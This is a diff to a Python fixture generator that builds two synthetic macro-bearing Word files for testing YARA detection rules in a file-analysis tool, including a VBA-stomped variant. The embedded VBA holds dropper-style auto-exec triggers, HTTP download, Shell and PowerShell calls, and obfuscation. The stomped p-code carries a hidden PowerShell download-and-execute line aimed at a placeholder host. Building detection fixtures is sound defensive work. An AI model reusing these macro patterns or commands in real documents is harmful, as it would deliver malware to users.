@@ -1,63 +1,29 @@
 #!/usr/bin/env python3
-# scripts/misc/generate_macro_dropper_docm.py — One-shot fixture generator
-# for `examples/office/macro-dropper.docm`.
+# scripts/misc/generate_macro_dropper_docm.py — fixture generator for
 #
-# Produces a synthetic but **structurally valid** macro-bearing OOXML
-# document that anchors the entire `office-macros.yar` VBA threat
-# cluster. All payload strings are inert plaintext stored UNCOMPRESSED
-# inside an auxiliary part — the file does NOT contain any executable
-# code, real OLE-CFB `vbaProject.bin`, or working macro. The intent is
-# a deterministic YARA-rule-coverage fixture, not a runnable malware
-# sample.
+#   examples/office/macro-dropper.docm  — macros that exercise the VBA rules
+#                                         in src/rules/office-macros.yar
+#   examples/office/vba-stomped.docm    — a stomped module (T1564.007)
 #
-# Why this works:
+# Both carry a real vbaProject.bin (CFB + MS-OVBA-compressed source, built
+# by vba_project_writer.py) deflated inside the zip, like a document saved
+# by Word. Loupe decompresses the source and appends it to the YARA input
+# (vbaYaraBuffer), so these fixtures cover that whole path. The macros are
+# inert: the p-code is a stand-in, so Office would not run them.
 #
-#   • Loupe's docm/docx routes (`src/app/app-load.js::_rendererDispatch.docx`)
-#     run YARA against `currentResult.buffer` — i.e. the raw .docm zip
-#     bytes — because content-renderer.js does not set `_rawText`, so
-#     the auto-yara fallback at `app-load.js:635` never fires and the
-#     `cr.yaraBuffer || cr.buffer` accessor in `app-yara.js` returns
-#     the original ArrayBuffer.
-#
-#   • Every rule in `src/rules/office-macros.yar` gates on a magic
-#     check `(uint32(0)==0xE011CFD0 or uint16(0)==0x4B50 or
-#     uint32(0)==0x74725C7B)` and then matches LITERAL substrings
-#     anywhere in the file. A ZIP starts with `PK\x03\x04` →
-#     `uint16(0) == 0x4B50` → magic gate passes.
-#
-#   • Storing the VBA-source part with compression method 0 (STORED)
-#     means the literal bytes appear verbatim inside the zip — no
-#     deflate dictionary mangling — so the rule string matches hit on
-#     a single contiguous run.
-#
-# Anchored rule cluster (18 rules brought from unanchored → anchored):
-#
-#   `Office_Macro_Project_Present` (already fires on baseline docm)
-#   `PPAM_PPTM_AddIn`              (already fires on baseline docm)
-#   `VBA_AutoExec_Trigger`         (high)
-#   `VBA_Shell_Execution`          (critical)
-#   `VBA_Download_Capability`      (critical, needs 2 of 8 HTTP objects)
-#   `VBA_Obfuscation_Techniques`   (high, needs 3 of 9 string ops)
-#   `VBA_PowerShell_Invocation`    (critical)
-#   `VBA_Environment_Enumeration`  (medium, needs 2 of 6 env probes)
-#   `VBA_File_System_Write`        (high)
-#   `VBA_Registry_Manipulation`    (high, needs 2 of 7 registry tokens)
-#   `VBA_Scheduled_Task_Persistence` (critical)
-#   `VBA_MSHTA_Invocation`         (critical)
-#   `VBA_Certutil_Decode`          (critical)
-#   `VBA_Sleep_Delay`              (medium, needs 2 of 4 sleep tokens)
-#   `VBA_GetObject_WMI`            (high)
-#   `VBA_Shell_Application_Abuse`  (high)
-#   `VBA_NewObject_PowerShell`     (critical)
-#   `VBA_WbemDisp_WMI`             (high)
-#   `Office_Remote_Template_Injection` (critical, via .rels)
+# The .rels parts stay STORED so the raw-byte relationship rules
+# (Office_Remote_Template_Injection etc.) still see them.
 #
 # Run from the repo root:
 #     python scripts/misc/generate_macro_dropper_docm.py
 import zipfile, pathlib, sys, io
 
+sys.path.insert(0, str(pathlib.Path(__file__).resolve().parent))
+import vba_project_writer  # noqa: E402
+
 ROOT = pathlib.Path(__file__).resolve().parent.parent.parent
 OUT  = ROOT / 'examples' / 'office' / 'macro-dropper.docm'
+OUT_STOMPED = ROOT / 'examples' / 'office' / 'vba-stomped.docm'
 
 # ── Minimal OOXML scaffold ──────────────────────────────────────────
 # Just enough for DocxParser to parse() without throwing. The
@@ -68,7 +34,6 @@ CONTENT_TYPES = b'''<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
   <Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>
   <Default Extension="xml" ContentType="application/xml"/>
   <Default Extension="bin" ContentType="application/vnd.ms-office.vbaProject"/>
-  <Default Extension="bas" ContentType="text/plain"/>
   <Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/>
   <Override PartName="/docProps/core.xml" ContentType="application/vnd.openxmlformats-package.core-properties+xml"/>
 </Types>
@@ -107,22 +72,11 @@ CORE_PROPS = b'''<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
 </cp:coreProperties>
 '''
 
-# Stub for the vbaProject.bin part — Loupe doesn't dereference it, but
-# the filename string `vbaProject.bin` must appear at least once for
-# `Office_Macro_Project_Present` (already covered by the relationship).
-VBA_PROJECT_BIN_STUB = b'\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1' + b'\x00' * 56  # MS-CFB magic + pad
-
-# ── The payload string blob ─────────────────────────────────────────
-# Synthetic VBA source containing every literal string each rule keys
-# on. Stored UNCOMPRESSED inside the zip so the bytes appear contiguous
-# in the .docm file. Comments labelled with the rule each line anchors.
-#
-# NOTE: This is plausibly-shaped VBA, but it does NOT execute — the
-# .docm has no real OLE-CFB vbaProject.bin and Word would silently
-# discard the .bas part on open.
+# ── Macro source ────────────────────────────────────────────────────
+# Comments name the rule each block anchors.
 VBA_PAYLOAD = b'''Attribute VB_Name = "ThisDocument"
 
-' VBA_AutoExec_Trigger / Office_Macro_Project_Present  (Attribute VB_)
+' VBA_AutoExec_Trigger / Office_Macro_Project_Present
 Sub AutoOpen()
     Document_Open
 End Sub
@@ -143,7 +97,7 @@ Sub Document_BeforeSave()
     Workbook_BeforeClose
 End Sub
 
-' VBA_Download_Capability  (needs 2 of 8 HTTP factories)
+' VBA_Download_Capability  (HTTP object + saved response)
 Sub PayloadFetch()
     Dim h As Object
     Set h = CreateObject("MSXML2.XMLHTTP")
@@ -221,7 +175,7 @@ Sub WmiRecon()
     Debug.Print Application.UserName
 End Sub
 
-' VBA_Obfuscation_Techniques  (3 of 9 string-construction ops)
+' VBA_Obfuscation_Techniques  (2 of StrReverse / CallByName / base64)
 Sub Obfuscated()
     Dim s As String
     s = Chr(80) & Chr(111) & Chr(119)
@@ -235,7 +189,7 @@ Sub Obfuscated()
     CallByName Application, "Run", VbMethod
 End Sub
 
-' VBA_Sleep_Delay  (2 of 4 sleep tokens)
+' VBA_Sleep_Delay
 Sub Anti()
     Sleep 5000
     Application.Wait Now + TimeValue("00:00:05")
@@ -247,7 +201,21 @@ End Sub
 Sub NewObjPosh()
     Shell "powershell.exe -Command New-Object System.Net.WebClient"
 End Sub
+
+' VBA_ActiveX_Control  (fires when the control paints, no click needed)
+Sub InkPicture1_Painting(ByVal hDC As Long, ByVal Rect As Long)
+    AutoOpen
+End Sub
 '''
+
+# ── Stomped project ─────────────────────────────────────────────────
+# The module's source was replaced by its Attribute lines; the p-code
+# still holds the dropper's strings. VbaProject flags the mismatch.
+STOMPED_SOURCE = 'Attribute VB_Name = "ThisDocument"\r\nAttribute VB_Base = "1Normal.ThisDocument"\r\n'
+STOMPED_PCODE = vba_project_writer.pcode_with_strings(
+    'Document_Open', 'WScript.Shell', 'Run',
+    'powershell -nop -w hidden -c iex (iwr http://stage.example.invalid/p.ps1)')
+
 
 
 def _write_stored(zf: zipfile.ZipFile, name: str, data: bytes) -> None:
@@ -263,23 +231,35 @@ def _write_stored(zf: zipfile.ZipFile, name: str, data: bytes) -> None:
     zf.writestr(zi, data)
 
 
+def _docm(vba_bin: bytes) -> bytes:
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, 'w') as zf:
+        _write_stored(zf, '[Content_Types].xml',          CONTENT_TYPES)
+        _write_stored(zf, '_rels/.rels',                   ROOT_RELS)
+        _write_stored(zf, 'word/_rels/document.xml.rels',  DOC_RELS)
+        _write_stored(zf, 'word/document.xml',             DOCUMENT)
+        _write_stored(zf, 'docProps/core.xml',             CORE_PROPS)
+        zi = zipfile.ZipInfo('word/vbaProject.bin', date_time=(1980, 1, 1, 0, 0, 0))
+        zi.compress_type = zipfile.ZIP_DEFLATED
+        zf.writestr(zi, vba_bin)
+    return buf.getvalue()
+
+
 def main() -> None:
     OUT.parent.mkdir(parents=True, exist_ok=True)
-    buf = io.BytesIO()
-    with zipfile.ZipFile(buf, 'w', zipfile.ZIP_DEFLATED) as zf:
-        # Scaffold parts — small, fine to deflate.
-        _write_stored(zf, '[Content_Types].xml',                 CONTENT_TYPES)
-        _write_stored(zf, '_rels/.rels',                          ROOT_RELS)
-        _write_stored(zf, 'word/_rels/document.xml.rels',         DOC_RELS)
-        _write_stored(zf, 'word/document.xml',                    DOCUMENT)
-        _write_stored(zf, 'docProps/core.xml',                    CORE_PROPS)
-        _write_stored(zf, 'word/vbaProject.bin',                  VBA_PROJECT_BIN_STUB)
-        # Payload part — STORED so the VBA pattern strings appear
-        # verbatim in the .docm bytes.
-        _write_stored(zf, 'word/vbaModuleSource.bas',             VBA_PAYLOAD)
-
-    OUT.write_bytes(buf.getvalue())
-    sys.stdout.write(f'Wrote {OUT}  ({len(buf.getvalue())} bytes)\n')
+    dropper = vba_project_writer.build([{
+        'name': 'ThisDocument', 'document': True,
+        'source': VBA_PAYLOAD.decode('latin-1').replace('\r\n', '\n').replace('\n', '\r\n'),
+        'pcode': vba_project_writer.pcode_with_strings('AutoOpen'),
+    }])
+    stomped = vba_project_writer.build([{
+        'name': 'ThisDocument', 'document': True,
+        'source': STOMPED_SOURCE, 'pcode': STOMPED_PCODE,
+    }])
+    for path, vba_bin in ((OUT, dropper), (OUT_STOMPED, stomped)):
+        data = _docm(vba_bin)
+        path.write_bytes(data)
+        sys.stdout.write(f'Wrote {path}  ({len(data)} bytes)\n')
 
 
 if __name__ == '__main__':
